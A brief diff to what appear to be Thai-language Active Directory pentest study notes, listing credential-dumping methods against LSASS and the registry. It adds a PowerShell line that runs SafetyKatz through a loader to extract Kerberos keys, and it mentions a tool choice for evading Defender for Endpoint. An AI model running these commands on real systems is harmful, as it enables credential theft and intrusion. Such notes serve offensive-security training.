@@ -47,6 +47,9 @@
 - **Dump จาก LSASS**
     - Mimikatz (`sekurlsa::ekeys`)
     - SafetyKatz
+```powershell
+C:\AD\Tools\Loader.exe -Path C:\AD\Tools\SafetyKatz.exe -args "sekurlsa::evasive-keys" "exit"
+```
     - MiniDumpDotNet _(ใช้ตอน MDE เปิดอยู่)_
 - **Dump จาก Registry (ไม่แตะ LSASS)**
     - SafetyKatz (`lsadump::sam`, `lsadump::lsa`)
